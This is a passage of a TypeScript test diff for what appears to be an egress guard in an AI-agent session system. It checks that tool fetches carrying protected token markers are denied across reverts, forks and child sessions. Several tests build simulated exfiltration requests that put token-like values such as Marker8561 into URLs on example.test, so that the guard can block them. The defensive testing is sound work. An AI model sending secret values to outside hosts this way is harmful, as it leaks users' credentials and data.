+it.effect("leaves everything in place when the disk is too full to keep what a revert removes", () =>
+  Effect.gen(function* () {
+    const fixture = yield* setup()
+    const bus = yield* Bus.Service
+    const database = yield* Database.Service
+    const turn = yield* acceptStep(fixture.egress, header("enforce", ""))
+    const session = turn.session
+    const tool = yield* settledTool(session.id, "read", "TOKEN=Marker8561 " + "x".repeat(4 * 1024 * 1024))
+    const revert = bus.publish(SessionEvent.RevertEvent.Committed, {
+      sessionID: session.id,
+      to: SessionMessage.ID.make(turn.envelope.sources[0].messageID!),
+    })
+    const pages = yield* database.db.get<{ page_count: number }>(sql`pragma page_count`)
+    yield* database.db.run(sql.raw(`pragma max_page_count = ${pages!.page_count + 100}`))
+    expect(Exit.isFailure(yield* Effect.exit(revert))).toBe(true)
+    expect(yield* database.db.all(sql`select id from session_message where id = ${tool.messageID}`)).toHaveLength(1)
+    yield* database.db.run(sql`pragma max_page_count = 1073741823`)
+    yield* revert
+    const result = yield* inTurn(fixture.egress, session, (envelope) =>
+      fetchInput(envelope, "https://example.test/Marker8561"),
+    )
+    expect(result.message).toContain("carries protected content")
+  }),
+)
+
+for (const origin of ["fork source", "child"]) {
+  it.effect("applies verified typing only to the prompt from its own " + origin, () =>
+    Effect.gen(function* () {
+      const fixture = yield* setup()
+      const sessions = yield* Session.Service
+      const root = yield* acceptStep(fixture.egress, header("enforce", ""))
+      const target = origin === "fork source" ? yield* sessions.fork({ sessionID: root.session.id }) : root.session
+      const source = origin === "fork source" ? root.session : yield* sessions.create({ parentID: target.id })
+      yield* acceptStep(fixture.egress, header("enforce", ""), "My course ID is Marker8456", [], source)
+      const show = Effect.fnUntraced(function* (session: Session.Info) {
+        const id = yield* publishAnswer(session.id, "Marker8456")
+        yield* shown(session.id, id, ["TOKEN=Marker8456"])
+      })
+      const check = Effect.fnUntraced(function* () {
+        const step = yield* acceptStep(fixture.egress, header("enforce", ""), typed, [], target)
+        return yield* direct(
+          fixture.egress,
+          step.envelope,
+          fetchInput(step.envelope, "https://example.test/Marker8456"),
+        )
+      })
+      yield* show(source)
+      expect((yield* check()).effect).toBe("allow")
+      expect((yield* fixture.state.read(target.id))?.closed).toBe(0)
+      // The blob is identical, but the other session has no verified student input for it.
+      const sibling = yield* sessions.create({ parentID: target.id })
+      yield* show(sibling)
+      const result = yield* check()
+      expect(result.effect).toBe("mandatory-deny")
+      expect(result.message).toContain("carries protected content")
+    }),
+  )
+}
+
+it.effect("refuses both partial matches and unchecked requests without closing the session", () =>
+  Effect.gen(function* () {
+    const fixture = yield* setup()
+    const database = yield* Database.Service
+    const first = yield* acceptStep(fixture.egress, header("enforce", ""))
+    const session = first.session.id
+    const early = yield* publishAnswer(session, "early")
+    const later = yield* publishAnswer(session, "Marker8461")
+    yield* shown(session, early, ["missing prompt"])
+    yield* shown(session, later, ["TOKEN=Marker8461"])
+    yield* database.db
+      .delete(InstructionBlobTable)
+      .where(eq(InstructionBlobTable.hash, Instructions.hash(["missing prompt"])))
+      .run()
+    const step = yield* acceptStep(fixture.egress, header("enforce", ""), typed, [], first.session)
+    for (const [value, reason] of [
+      ["Marker8461", "carries protected content"],
+      ["notes", "could not be checked"],
+    ]) {
+      const result = yield* direct(
+        fixture.egress,
+        step.envelope,
+        fetchInput(step.envelope, "https://example.test/" + value),
+      )
+      expect(result.effect).toBe("mandatory-deny")
+      expect(result.message).toContain(reason)
+      expect((yield* fixture.state.read(session))?.closed).toBe(0)
+    }
   }),
 )
